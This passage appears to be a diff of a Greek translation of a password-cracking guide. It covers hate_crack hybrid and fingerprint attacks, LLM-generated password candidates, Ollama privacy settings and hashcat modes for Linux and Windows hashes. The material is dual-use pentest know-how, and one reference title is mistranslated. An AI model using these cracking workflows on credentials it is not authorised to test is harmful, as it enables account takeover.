-**Περιόρισε τις επιθέσεις με βάση τα αποτελέσματα.** Το Fingerprint (`5`) επεκτείνει επαναληπτικά τους κωδικούς πρόσβασης που μόλις αποκρυπτογραφήθηκαν, αυξάνοντας το μήκος των τμημάτων, αντί να επεκτείνει ξανά ολόκληρο το corpus σε κάθε γύρο· το όριο keyspace συνδυασμών παραλείπει ένα υπερβολικά μεγάλο πέρασμα `-a 1`. Το Hybrid (`7`) δοκιμάζει πρώτα φθηνότερους διακοσμητές `?s?d` και κατόπιν ευρύτερες μάσκες προσθήκης στην αρχή/στο τέλος `?a`, με το `hcatHybridMaxRuntime` να θέτει ανώτατο όριο στη διάρκεια εκτέλεσης. Αυτό έχει σημασία επειδή το κόστος ενός hybrid περάσματος ισούται με το μέγεθος της wordlist επί τον χώρο της μάσκας, οπότε μια ευρεία μάσκα σε μεγάλη λίστα μπορεί να ξεπεράσει κατά πολύ τα αρχικά περάσματα.<sup>[[13]](#references)[[14]](#references)</sup>
+**Ορίστε όρια στις επιθέσεις με βάση την ανατροφοδότηση.** Το Fingerprint (`5`) επεκτείνει επαναληπτικά τους νεοανακτημένους κωδικούς πρόσβασης, αυξάνοντας το μήκος των τμημάτων, αντί να επεκτείνει ξανά όλο το σώμα κειμένου σε κάθε γύρο· το όριο χώρου κλειδιών συνδυασμών παραλείπει μια υπερβολικά μεγάλη εκτέλεση `-a 1`. Το Hybrid (`7`) δοκιμάζει πρώτα φθηνότερες διακοσμήσεις `?s?d` και έπειτα ευρύτερες μάσκες προσθήκης στην αρχή ή στο τέλος `?a`, ενώ το `hcatHybridMaxRuntime` περιορίζει τη διάρκεια εκτέλεσης. Αυτό έχει σημασία επειδή το κόστος μιας υβριδικής εκτέλεσης είναι το μέγεθος της λίστας λέξεων επί τον χώρο της μάσκας, οπότε μια ευρεία μάσκα σε μεγάλη λίστα μπορεί να ξεπεράσει κατά πολύ τις αρχικές εκτελέσεις.<sup>[[13]](#references)[[14]](#references)</sup>
 
-**Δημιούργησε υποψήφιους κωδικούς από ανακτημένους κωδικούς πρόσβασης με ένα τοπικό LLM.** Αφού ένα αρχικό πέρασμα δημιουργήσει ένα μη κενό `<hashfile>.out`, η επίθεση LLM του hate_crack (main menu `12`, υπομενού **Cracked passwords** `3`) μπορεί να συμπεράνει basewords, έτη, επιθήματα και χρήση κεφαλαίων/πεζών ειδικά για τον στόχο και, στη συνέχεια, να υποβάλει νέους υποψήφιους κωδικούς στο Hashcat. Σε μικρά corpora μπορούν να συμπεριληφθούν ανακτημένα plaintexts στο prompt του μοντέλου· τα μεγαλύτερα corpora συνοψίζονται σε στατιστικά. Έτσι γενικεύονται τα μοτίβα που παρατηρήθηκαν, αντί απλώς να επαναλαμβάνονται οι σταθεροί [κανόνες](#explain-and-profile-rule-files) ή οι [μάσκες](#hashcat-attacks) παραπάνω.<sup>[[13]](#references)[[14]](#references)</sup>
+**Δημιουργήστε υποψήφιους κωδικούς από ανακτημένους κωδικούς πρόσβασης με ένα τοπικό LLM.** Αφού μια αρχική εκτέλεση παράγει ένα μη κενό `<hashfile>.out`, η επίθεση LLM του hate_crack (κύριο μενού `12`, υπομενού **Σπασμένοι κωδικοί πρόσβασης** `3`) μπορεί να συναγάγει βασικά λεκτικά, χρόνια, επιθήματα και χρήση κεφαλαίων/πεζών ανάλογα με τον στόχο και έπειτα να υποβάλει νέους υποψήφιους κωδικούς στο Hashcat. Σε μικρά σώματα κειμένου, τα ανακτημένα κείμενα απλού κειμένου μπορούν να συμπεριληφθούν στην προτροπή του μοντέλου· τα μεγαλύτερα σώματα συνοψίζονται σε στατιστικά στοιχεία. Έτσι γενικεύονται τα μοτίβα που παρατηρήθηκαν, αντί να αναπαράγονται απλώς οι προκαθορισμένοι [κανόνες](#explain-and-profile-rule-files) ή οι [μάσκες](#hashcat-attacks) παραπάνω.<sup>[[13]](#references)[[14]](#references)</sup>
 
-Ρύθμισε στο `.env` του hate_crack ένα τοπικό μοντέλο Ollama που ήδη εξυπηρετεί αιτήματα· το hate_crack δεν κατεβάζει αυτόματα το μοντέλο. Το `OLLAMA_NO_CLOUD=true` απορρίπτει μοντέλα με ετικέτα cloud και διευθύνσεις endpoint εκτός δικτύου. Ένα endpoint localhost από μόνο του δεν αρκεί: το Ollama μπορεί να προωθήσει απομακρυσμένα αιτήματα σε μοντέλο `-cloud`, ενώ τα prompts μπορεί να περιέχουν ανακτημένα plaintexts ή στατιστικά του corpus. Αυτή η ρύθμιση εξακολουθεί να επιτρέπει endpoints σε ιδιωτικά δίκτυα και δεν μπορεί να αποκλείσει έναν proxy μεταφοράς, γι' αυτό επαλήθευσε τη διαδρομή inference πριν στείλεις δεδομένα πελατών.<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
+Διαμορφώστε ένα ήδη διαθέσιμο τοπικό μοντέλο Ollama στο `.env` του hate_crack· το μοντέλο δεν λαμβάνεται αυτόματα. Η ρύθμιση `OLLAMA_NO_CLOUD=true` απορρίπτει μοντέλα με ετικέτα cloud και διευθύνσεις απομακρυσμένων τελικών σημείων. Ένα τελικό σημείο localhost από μόνο του δεν αρκεί: το Ollama μπορεί να προωθήσει απομακρυσμένα ένα μοντέλο `-cloud`, ενώ οι προτροπές μπορεί να περιέχουν ανακτημένα κείμενα απλού κειμένου ή στατιστικά στοιχεία του σώματος κειμένου. Αυτή η ρύθμιση εξακολουθεί να επιτρέπει τελικά σημεία ιδιωτικού δικτύου και δεν μπορεί να αποκλείσει έναν διαμεσολαβητή μεταφοράς, οπότε επαληθεύστε τη διαδρομή εξαγωγής συμπερασμάτων προτού στείλετε δεδομένα πελατών.<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
 
 ```dotenv
 LLM_BACKEND=ollama
@@ -983,15 +983,15 @@ hate_crack hashes.txt 1000
 # Select 12 (LLM Attack), then 3 (Cracked passwords).
 ```
 
-Συγκρίνετε την απόδοση των υποψηφίων με φθηνότερες εκτελέσεις rule, mask και εκτελέσεις εκπαιδευμένες στον στόχο, προτού διαθέσετε μεγαλύτερο budget. Το μοντέλο δημιουργεί εικασίες· το Hashcat εξακολουθεί να τις δοκιμάζει έναντι των hashes.<sup>[[13]](#references)[[14]](#references)</sup>
+Συγκρίνετε την απόδοση υποψήφιων κωδικών με εκείνη των φθηνότερων εκτελέσεων κανόνων, μασκών και μοντέλων εκπαιδευμένων στον στόχο, προτού διαθέσετε μεγαλύτερο προϋπολογισμό. Το μοντέλο δημιουργεί εικασίες· το Hashcat εξακολουθεί να τις δοκιμάζει απέναντι στα hashes.<sup>[[13]](#references)[[14]](#references)</sup>
 
-#### Hashcat modes
+#### <span class="translation-source-anchor" id="hashcat-modes"></span>Λειτουργίες του Hashcat
 
 ```bash
 hashcat --example-hashes | grep -B1 -A2 "NTLM"
 ```
 
-Cracking Linux Hashes - αρχείο /etc/shadow
+Σπάσιμο κατακερματισμών Linux - αρχείο /etc/shadow
 
 ```
  500 | md5crypt $1$, MD5(Unix)                          | Operating-Systems
@@ -1000,14 +1000,14 @@ Cracking Linux Hashes - αρχείο /etc/shadow
 1800 | sha512crypt $6$, SHA512(Unix)                    | Operating-Systems
 ```
 
-Παραβίαση Windows Hashes
+Σπάσιμο κατακερματισμών Windows
 
 ```
 3000 | LM                                               | Operating-Systems
 1000 | NTLM                                             | Operating-Systems
 ```
 
-Cracking Hashes σε Κοινές Εφαρμογές
+Σπάσιμο κατακερματισμών συνηθισμένων εφαρμογών
 
 ```
   900 | MD4                                              | Raw Hash
@@ -1023,21 +1023,21 @@ Cracking Hashes σε Κοινές Εφαρμογές
 
 ## <span class="translation-source-anchor" id="references"></span>Πηγές
 
-- [1] [Μέσα στο GoBruteforcer: προεπιλεγμένες ρυθμίσεις διακομιστών που δημιουργούνται από AI, αδύναμοι κωδικοί πρόσβασης και καμπάνιες εστιασμένες στα crypto](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
-- [2] [John the Ripper: `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
-- [3] [Παραδείγματα hash του Hashcat και modes του Microsoft Office](https://hashcat.net/wiki/doku.php?id=example_hashes)
-- [4] [Επίθεση combinator του Hashcat](https://hashcat.net/wiki/doku.php?id=combinator_attack)
-- [5] [Σχεδιασμός κληρονομιάς διαπιστευτηρίων](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
-- [6] [Repository HashcatRosetta](https://github.com/bandrel/HashcatRosetta)
-- [7] [Υλοποίηση debug-file του Hashcat](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
+- [1] [Μέσα στο GoBruteforcer: προεπιλεγμένες ρυθμίσεις διακομιστών που δημιουργούνται από AI, αδύναμοι κωδικοί πρόσβασης και εκστρατείες με επίκεντρο τα κρυπτονομίσματα](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
+- [2] [Τζον ο Αντεροβγάλτης: `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
+- [3] [Παραδείγματα κατακερματισμών Hashcat και λειτουργίες Microsoft Office](https://hashcat.net/wiki/doku.php?id=example_hashes)
+- [4] [Επίθεση συνδυασμού του Hashcat](https://hashcat.net/wiki/doku.php?id=combinator_attack)
+- [5] [Σχεδιασμός διαχείρισης διαπιστευτηρίων](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
+- [6] [Αποθετήριο HashcatRosetta](https://github.com/bandrel/HashcatRosetta)
+- [7] [Υλοποίηση αρχείου αποσφαλμάτωσης του Hashcat](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
 - [8] [Βοήθεια γραμμής εντολών του Hashcat](https://github.com/hashcat/hashcat/blob/master/docs/hashcat-help.md)
-- [9] [HashcatRosetta: Διαβάζοντας τη Στήλη της Ροζέτας του password cracking](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
-- [10] [Repository και χρήση του PCFG Cracker](https://github.com/lakiw/pcfg_cracker)
-- [11] [Repository και οδηγός χρήσης του OMEN](https://github.com/RUB-SysSec/OMEN)
-- [12] [Αρχικό issue του Spoonman και σχεδιασμός παραγωγής κανόνων](https://github.com/trustedsec/hate_crack/issues/169)
-- [13] [Repository και τεκμηρίωση επιθέσεων του hate_crack](https://github.com/trustedsec/hate_crack)
+- [9] [HashcatRosetta: Διαβάζοντας τη Rosetta Stone του σπασίματος κωδικών πρόσβασης](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
+- [10] [Αποθετήριο και χρήση του PCFG Cracker](https://github.com/lakiw/pcfg_cracker)
+- [11] [Αποθετήριο και οδηγός χρήσης του OMEN](https://github.com/RUB-SysSec/OMEN)
+- [12] [Αρχικό ζήτημα του Spoonman και σχεδιασμός παραγωγής κανόνων](https://github.com/trustedsec/hate_crack/issues/169)
+- [13] [Αποθετήριο hate_crack και τεκμηρίωση επιθέσεων](https://github.com/trustedsec/hate_crack)
 - [14] [Τι νέο υπάρχει στο hate_crack από την έκδοση 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
 - [15] [Πολιτική προορισμού LLM του hate_crack](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [Χρήση του bkcrack](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [Εκμάθηση γνωστού plaintext του bkcrack](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [17] [Εκμάθηση του bkcrack με γνωστό απλό κείμενο](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
 {{#include ../banners/hacktricks-training.md}}
